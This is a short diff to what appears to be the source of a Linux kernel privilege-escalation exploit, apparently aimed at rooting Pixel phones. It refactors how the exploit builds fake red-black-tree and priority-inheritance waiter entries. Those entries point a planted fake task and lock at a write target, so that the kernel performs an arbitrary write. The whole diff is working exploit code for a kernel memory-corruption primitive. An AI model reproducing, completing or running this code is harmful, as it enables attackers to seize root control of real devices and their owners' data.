@@ -307,6 +307,10 @@ namespace lsprivilege::route {
             /* 6.1 compact write route (Root-My-Pixel-Payloads src/61/fops.c): tree/pi parents carry
          * the write value, children the write target; waiter->task is the
          * payload fake_task (planted fields for the PI walk). */
+            const select_stack::CompactWaiterEntryWords entries =
+                    select_stack::compact_waiter_entry_words(
+                        *request, session::g_exploit_session.heap.current.fake_parent,
+                        session::g_exploit_session.heap.current.fake_right);
             const bool split_waiter =
                     context->profile.waiter_prio_offset(
                             kernel::FAKE_WAITER_PRIO_OFF_SPLIT) ==
@@ -315,12 +319,12 @@ namespace lsprivilege::route {
                     select_stack::compact_prio_word(
                             split_waiter, kernel::FAKE_WAITER_PRIO);
             struct pselect_waiter_word words[] = {
-                {2, (session::g_exploit_session.heap.current.fake_right), "tree_pc"},
-                {3, 0, "tree_right"},
-                {4, request->target, "tree_left"},
-                {5, (session::g_exploit_session.heap.current.fake_right), "pi_pc"},
-                {6, 0, "pi_right"},
-                {7, request->target, "pi_left"},
+                {2, entries.tree_parent_color, "tree_pc"},
+                {3, entries.tree_right, "tree_right"},
+                {4, entries.tree_left, "tree_left"},
+                {5, entries.pi_parent_color, "pi_pc"},
+                {6, entries.pi_right, "pi_right"},
+                {7, entries.pi_left, "pi_left"},
                 {8, (session::g_exploit_session.heap.current.fake_task), "task"},
                 {9, (session::g_exploit_session.heap.current.fake_lock), "lock"},
                 {10, prio_word, "wake_prio"},
